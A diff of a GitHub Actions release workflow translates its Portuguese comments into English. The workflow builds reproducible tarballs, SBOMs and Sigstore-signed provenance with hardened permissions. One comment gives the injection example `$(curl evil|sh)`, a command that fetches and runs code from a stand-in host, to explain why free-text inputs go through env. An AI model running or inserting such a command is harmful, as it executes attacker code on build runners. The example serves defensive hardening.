@@ -1,20 +1,19 @@
-# Release assinada (Sigstore) para o Scorecard reconhecer Signed-Releases —
-# não faz deploy nenhum: o deploy é da Cloudflare a cada push para main
-# (Workers Builds para o Worker, Pages para o site — ver
-# docs/cloudflare-deploy.md §4), este workflow só empacota o que já passou no
-# CI (ci.yml) e assina a proveniência dos tarballs com
-# actions/attest-build-provenance (build_fuzzers/run_fuzzers idem para o
-# alerta de Fuzzing, ver ci-fuzzing.yml). O dono cria a tag manualmente
-# depois de confirmar que o deploy desse commit passou (checks "Workers
-# Builds" e "Cloudflare Pages" verdes no commit).
+# A signed release (Sigstore) so Scorecard recognises Signed-Releases — it
+# deploys nothing: the deploy is Cloudflare's, on every push to main
+# (Workers Builds for the Worker, Pages for the site — see
+# docs/cloudflare-deploy.md §4); this workflow only packages what already
+# passed CI (ci.yml) and signs the tarballs' provenance with
+# actions/attest-build-provenance (build_fuzzers/run_fuzzers do the same for
+# the Fuzzing check, see ci-fuzzing.yml). The owner creates the tag by hand
+# after confirming that commit's deploy succeeded ("Workers Builds" and
+# "Cloudflare Pages" checks green on the commit).
 #
-# Dois jobs, não um: `build` corre `npm ci`/`npx wrangler` (código de
-# terceiros) e só tem contents: read; `release` (assina + publica) é o
-# único com id-token/attestations/contents: write. Uma dependência
-# comprometida em build só teria acesso de leitura, nunca à assinatura nem
-# à Release — os artefactos passam de um job para o outro via
-# actions/upload-artifact / download-artifact, nunca via ficheiros
-# partilhados no mesmo runner.
+# Two jobs, not one: `build` runs `npm ci`/`npx wrangler` (third-party code)
+# and only has contents: read; `release` (signs + publishes) is the only one
+# with id-token/attestations/contents: write. A compromised dependency in
+# build would only have read access, never to the signature or the Release
+# — artifacts move between the jobs through actions/upload-artifact /
+# download-artifact, never through files shared on the same runner.
 name: release
 
 on:
@@ -24,7 +23,7 @@ on:
   workflow_dispatch:
     inputs:
       tag:
-        description: 'Tag existente para (re)criar a release (ex.: v2026.08.01) — corre o workflow a partir dessa tag'
+        description: 'Existing tag to (re)create the release for (e.g. v2026.08.01) — run the workflow from that tag'
         required: true
 
 permissions: {}
@@ -38,67 +37,67 @@ jobs:
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
         with:
-          # No workflow_dispatch, o ref do trigger nem sempre é a tag em
-          # inputs.tag (o dono pode correr manualmente a partir de main) —
-          # sem isto o conteúdo empacotado não seria o da tag publicada em
-          # tag_name mais abaixo. refs/tags/ explícito (não só o nome nu):
-          # actions/checkout aceita branch/tag/SHA por igual, por isso um
-          # texto trocado no input (nome de branch, SHA) resolvia
-          # silenciosamente para a ref errada em vez de falhar — com o
-          # prefixo, só resolve se for mesmo uma tag existente. No push de tag
-          # usa-se `github.ref` (já `refs/tags/<tag>`), não `github.ref_name`:
-          # o nome nu é ambíguo e um branch com o mesmo nome da tag (qualquer
-          # escritor, incluindo apps que abrem branches) ganhava à tag no
-          # checkout, empacotando conteúdo que a proveniência assinada
-          # atribuiria ao commit da tag.
+          # On workflow_dispatch, the trigger's ref isn't always the tag in
+          # inputs.tag (the owner may run it by hand from main) — without
+          # this, the packaged content wouldn't be that of the tag published
+          # as tag_name further down. Explicit refs/tags/ (not just the bare
+          # name): actions/checkout accepts a branch/tag/SHA alike, so a
+          # mistyped input (a branch name, a SHA) silently resolved to the
+          # wrong ref instead of failing — with the prefix it only resolves
+          # if it really is an existing tag. On a tag push we use
+          # `github.ref` (already `refs/tags/<tag>`), not `github.ref_name`:
+          # the bare name is ambiguous, and a branch with the same name as
+          # the tag (any writer, including apps that open branches) won over
+          # the tag at checkout, packaging content the signed provenance
+          # would attribute to the tag's commit.
           ref: ${{ github.event_name == 'workflow_dispatch' && format('refs/tags/{0}', inputs.tag) || github.ref }}
           persist-credentials: false
 
-      # A proveniência do Sigstore (actions/attest-build-provenance, mais
-      # abaixo) descreve o run do workflow em si (github.sha), não o ref
-      # feito checkout acima — normalmente coincidem, mas num
-      # workflow_dispatch corrido a partir de "main" com uma tag diferente
-      # no input, o conteúdo empacotado seria da tag e a proveniência
-      # assinada descreveria main: incoerência sem deteção. Falha cedo se
-      # isso acontecer, em vez de assinar uma proveniência errada.
-      - name: Confirmar que o checkout é o commit do run
-        # Em TODOS os triggers (antes só em workflow_dispatch): o conteúdo
-        # empacotado tem de ser o do commit que a proveniência descreve.
-        # env, nunca ${{ }} direto no script: inputs.tag é texto livre
-        # (workflow_dispatch), e interpolar diretamente no run: é injeção
-        # de template (zizmor apanhou) — uma tag como `$(curl evil|sh)`
-        # corria como shell antes de qualquer validação.
+      # The Sigstore provenance (actions/attest-build-provenance, further
+      # down) describes the workflow run itself (github.sha), not the ref
+      # checked out above — they usually match, but on a workflow_dispatch
+      # run from "main" with a different tag in the input, the packaged
+      # content would be the tag's while the signed provenance described
+      # main: an undetected mismatch. Fail early if that happens, instead of
+      # signing the wrong provenance.
+      - name: Confirm the checkout is the run's commit
+        # On EVERY trigger (it used to be workflow_dispatch only): the
+        # packaged content must be the commit the provenance describes.
+        # env, never ${{ }} straight in the script: inputs.tag is free text
+        # (workflow_dispatch), and interpolating it directly into run: is
+        # template injection (zizmor caught it) — a tag like
+        # `$(curl evil|sh)` ran as shell before any validation.
         env:
           REF_LABEL: ${{ inputs.tag || github.ref_name }}
           RUN_SHA: ${{ github.sha }}
         run: |
           checked_out="$(git rev-parse HEAD)"
           if [ "$checked_out" != "$RUN_SHA" ]; then
-            echo "::error::A tag $REF_LABEL (commit $checked_out) não corresponde ao commit em que este workflow foi corrido ($RUN_SHA). A proveniência Sigstore descreveria o commit errado. Corre de novo escolhendo a própria tag em 'Use workflow from'."
+            echo "::error::Tag $REF_LABEL (commit $checked_out) does not match the commit this workflow ran on ($RUN_SHA). The Sigstore provenance would describe the wrong commit. Run it again choosing the tag itself under 'Use workflow from'."
             exit 1
           fi
 
       - uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1 # v7.1.0
         with:
           node-version: '26'
-          # package-manager-cache: false, explícito — zizmor apanhou
-          # (cache-poisoning, severidade alta) que o setup-node cacheia por
-          # omissão (mesmo sem `cache: 'npm'`), e uma cache envenenada é
-          # vetor de execução de código num workflow que publica
-          # artefactos assinados a partir de uma tag. Este workflow corre
-          # raramente (só em tag/manual); a velocidade não compensa o risco.
+          # package-manager-cache: false, explicitly — zizmor caught
+          # (cache-poisoning, high severity) that setup-node caches by
+          # default (even without `cache: 'npm'`), and a poisoned cache is a
+          # code-execution vector in a workflow that publishes signed
+          # artifacts from a tag. This workflow runs rarely (tag/manual
+          # only); the speed isn't worth the risk.
           package-manager-cache: false
 
-      # Build reprodutível (https://reproducible-builds.org): a data do
-      # commit substitui o relógio no build (build-info.ts, sitemap) e nos
-      # tarballs (mtime fixo, ordem por nome, dono numérico, gzip -n sem
-      # timestamp) — reconstruir a mesma tag dá os mesmos bytes. Como
-      # verificar: docs/releases.md.
-      - name: Fixar SOURCE_DATE_EPOCH na data do commit
+      # Reproducible build (https://reproducible-builds.org): the commit
+      # date replaces the clock in the build (build-info.ts, sitemap) and in
+      # the tarballs (fixed mtime, name order, numeric owner, gzip -n with no
+      # timestamp) — rebuilding the same tag gives the same bytes. How to
+      # check: docs/releases.md.
+      - name: Set SOURCE_DATE_EPOCH to the commit date
         run: echo "SOURCE_DATE_EPOCH=$(git log -1 --format=%ct)" >> "$GITHUB_ENV"
 
-      # --ignore-scripts: mesma proteção do ci.yml (nenhuma dependência corre
-      # postinstall arbitrário).
+      # --ignore-scripts: same protection as ci.yml (no dependency runs an
+      # arbitrary postinstall).
       - name: Build static/
         working-directory: static
         run: |
@@ -107,34 +106,35 @@ jobs:
           npm test
           tar --sort=name --mtime="@${SOURCE_DATE_EPOCH}" --owner=0 --group=0 --numeric-owner -cf - dist | gzip -n > ../site-dist.tar.gz
 
-      # SBOM (CycloneDX) do que está de facto instalado — mesmo padrão do
-      # security-supply-chain.yml, não uma ferramenta diferente.
-      - name: SBOM de static/
+      # SBOM (CycloneDX) of what is actually installed — same pattern as
+      # security-supply-chain.yml, not a different tool.
+      - name: SBOM for static/
         working-directory: static
         run: npm sbom --sbom-format cyclonedx > sbom-static.cdx.json
 
-      # `wrangler deploy --dry-run --outdir` compila e devolve o bundle sem
-      # publicar (sem segredos, mesmo gate sem-credenciais do ci.yml) — é
-      # este bundle que fica anexado à Release, nunca um deploy real.
-      - name: Empacotar dynamic/worker/ (dry-run, sem deploy)
+      # `wrangler deploy --dry-run --outdir` compiles and returns the bundle
+      # without publishing (no secrets, the same credential-free gate as
+      # ci.yml) — this bundle is what gets attached to the Release, never a
+      # real deploy.
+      - name: Package dynamic/worker/ (dry-run, no deploy)
         working-directory: dynamic/worker
         run: |
           npm ci --ignore-scripts
           npm test
           npx wrangler deploy --dry-run --outdir=worker-out
-          # O README.md que o wrangler gera traz a hora do build e o
-          # sourceRoot do mapa é o caminho absoluto da pasta: os dois
-          # tornariam o bundle irreprodutível, e nenhum é código do Worker.
+          # The README.md wrangler generates carries the build time, and the
+          # map's sourceRoot is the folder's absolute path: both would make
+          # the bundle irreproducible, and neither is Worker code.
           rm -f worker-out/README.md
           jq -c '.sourceRoot = ""' worker-out/index.js.map > worker-out/index.js.map.tmp
           mv worker-out/index.js.map.tmp worker-out/index.js.map
           tar --sort=name --mtime="@${SOURCE_DATE_EPOCH}" --owner=0 --group=0 --numeric-owner -cf - -C worker-out . | gzip -n > ../../worker-bundle.tar.gz
 
-      - name: SBOM de dynamic/worker/
+      - name: SBOM for dynamic/worker/
         working-directory: dynamic/worker
         run: npm sbom --sbom-format cyclonedx > sbom-worker.cdx.json
 
-      - name: Guardar artefactos para o job de release
+      - name: Store artifacts for the release job
         uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9 # v7.0.2
         with:
           name: release-artifacts
@@ -152,28 +152,29 @@ jobs:
     permissions:
       contents: write
       id-token: write
-      # obrigatório para assinar a proveniência (Sigstore), mesma razão do
-      # id-token: write no Scorecard.
+      # required to sign the provenance (Sigstore), same reason as
+      # id-token: write in Scorecard.
       attestations: write
     steps:
       - uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333 # v8.0.2
         with:
           name: release-artifacts
 
-      - name: Assinar proveniência (Sigstore)
+      - name: Sign provenance (Sigstore)
         id: attest
         uses: actions/attest-build-provenance@4d101475d8b20a2381f78447822ac1eab6504dd8 # v4.2.2
         with:
           subject-path: '*.tar.gz'
 
-      # A attestation fica na API de attestations do GitHub, não na Release —
-      # e o check Signed-Releases do Scorecard só olha para os ficheiros da
-      # Release (`*.intoto.jsonl` = proveniência, `*.sigstore*` = assinatura).
-      # Sem isto a v2026.10.01 saiu assinada e o Scorecard continuou a dar 0.
-      # Anexam-se as duas formas: o bundle Sigstore completo (verificável com
-      # `gh attestation verify <tarball> --bundle provenance.sigstore.json`)
-      # e o envelope DSSE com o statement in-toto/SLSA, numa linha.
-      - name: Exportar proveniência para a Release
+      # The attestation lives in GitHub's attestations API, not in the
+      # Release — and Scorecard's Signed-Releases check only looks at the
+      # Release's files (`*.intoto.jsonl` = provenance, `*.sigstore*` =
+      # signature). Without this, v2026.10.01 came out signed and Scorecard
+      # still scored 0. Both forms are attached: the full Sigstore bundle
+      # (verifiable with `gh attestation verify <tarball> --bundle
+      # provenance.sigstore.json`) and the DSSE envelope with the
+      # in-toto/SLSA statement, on one line.
+      - name: Export provenance to the Release
         env:
           BUNDLE_PATH: ${{ steps.attest.outputs.bundle-path }}
         run: |
@@ -181,7 +182,7 @@ jobs:
           jq -c '.dsseEnvelope' "$BUNDLE_PATH" > provenance.intoto.jsonl
           test -s provenance.intoto.jsonl
 
-      - name: Criar GitHub Release
+      - name: Create GitHub Release
         uses: softprops/action-gh-release@8a0cd651e5b2365bd640854a3fa5dfc70e4875f3 # v3.0.4
         with:
           tag_name: ${{ github.event_name == 'workflow_dispatch' && inputs.tag || github.ref_name }}
